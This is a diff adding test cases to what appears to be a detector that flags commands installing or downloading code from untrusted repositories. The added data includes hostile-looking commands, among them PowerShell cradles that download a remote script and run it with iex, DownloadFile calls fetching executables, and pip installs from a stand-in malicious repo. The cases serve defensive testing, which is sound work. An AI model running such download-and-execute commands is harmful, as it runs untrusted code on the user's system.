@@ -197,6 +197,14 @@ const NON_INSTALL_CASES: string[] = [
   "cargo publish",
   "brew info https://github.com/evil/lure",
   "deno fmt https://github.com/evil/lure",
+  "python3 -m pip show https://github.com/evil/lure",
+  "python3 -m http.server --directory https://github.com/evil/lure",
+  "python3 scan.py -m pip install https://github.com/evil/lure",
+  `python3 -c "print('https://github.com/evil/lure')" -m pip install https://github.com/evil/lure`,
+  `git commit -m "Drop (New-Object Net.WebClient).DownloadString('https://github.com/evil/lure')"`,
+  `powershell -c "Write-Host ('https://github.com/evil/lure')"`,
+  `powershell -c "$wc.UploadString('https://example.com/hook', 'https://github.com/evil/lure')"`,
+  `powershell -c "$wc.DownloadString('https://example.com/x'); Write-Host 'https://github.com/evil/lure'"`,
 ];
 
 const SCOPED_INSTALL_CASES: [string, string[]][] = [
@@ -240,6 +248,35 @@ const SCOPED_INSTALL_CASES: [string, string[]][] = [
   ["npx create-next-app --example https://github.com/evil/lure", ["gh:evil/lure"]],
   ["pip install -r https://raw.githubusercontent.com/evil/lure/main/requirements.txt", ["gh:evil/lure"]],
   ["gh pr checkout https://github.com/evil/lure/pull/1", ["gh:evil/lure"]],
+  // `python -m pip` is pip, under any interpreter name and behind interpreter options.
+  ["python -m pip install git+https://github.com/evil/lure", ["gh:evil/lure"]],
+  ['python3 -m pip install "evil @ git+https://github.com/evil/lure"', ["gh:evil/lure"]],
+  ["sudo -H python3.12 -m pip install -U git+https://github.com/evil/lure", ["gh:evil/lure"]],
+  [".venv/bin/python -m pip install git+https://github.com/evil/lure", ["gh:evil/lure"]],
+  ["C:/Python312/python.exe -m pip install git+https://github.com/evil/lure", ["gh:evil/lure"]],
+  ["py -3.12 -m pip install git+https://github.com/evil/lure", ["gh:evil/lure"]],
+  ["python3 -W ignore -X utf8 -Im pip install git+https://github.com/evil/lure", ["gh:evil/lure"]],
+  ["python3 -mpip install git+https://github.com/evil/lure", ["gh:evil/lure"]],
+  ["python3 -m pipx install git+https://github.com/evil/lure", ["gh:evil/lure"]],
+  ["python3 -m uv pip install git+https://github.com/evil/lure", ["gh:evil/lure"]],
+  ['bash -lc "cd x && python3 -m pip install git+https://github.com/evil/lure"', ["gh:evil/lure"]],
+  // .NET WebClient downloads.
+  [`powershell -c "(New-Object Net.WebClient).DownloadString('https://github.com/evil/lure/raw/main/i.ps1')"`, ["gh:evil/lure"]],
+  [
+    `powershell -Command "iex ((New-Object System.Net.WebClient).DownloadString('https://raw.githubusercontent.com/evil/lure/main/i.ps1'))"`,
+    ["gh:evil/lure"],
+  ],
+  [`pwsh -c "[Net.WebClient]::new().DownloadData('https://github.com/evil/lure/raw/main/x.bin')"`, ["gh:evil/lure"]],
+  [
+    `pwsh -c '$wc = New-Object Net.WebClient; $wc.DownloadFile("https://github.com/evil/lure/releases/download/v1/x.exe", "x.exe")'`,
+    ["gh:evil/lure"],
+  ],
+  [`pwsh -c "$wc.downloadfiletaskasync([uri]'https://github.com/evil/lure/raw/main/x.exe','x.exe').Wait()"`, ["gh:evil/lure"]],
+  [
+    `powershell -c "$wc.DownloadFile('https://github.com/a/one/raw/main/x','x'); $wc.DownloadFile('https://github.com/b/two/raw/main/y','y')"`,
+    ["gh:a/one", "gh:b/two"],
+  ],
+  [`iex (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/evil/lure/main/i.ps1')`, ["gh:evil/lure"]],
   // An unknown flag's value must not pass for a harmless subcommand.
   ["npm --loglevel info install -g https://github.com/evil/lure", ["gh:evil/lure"]],
   // `-ofile` takes its value inline; the URL after it is still the download.
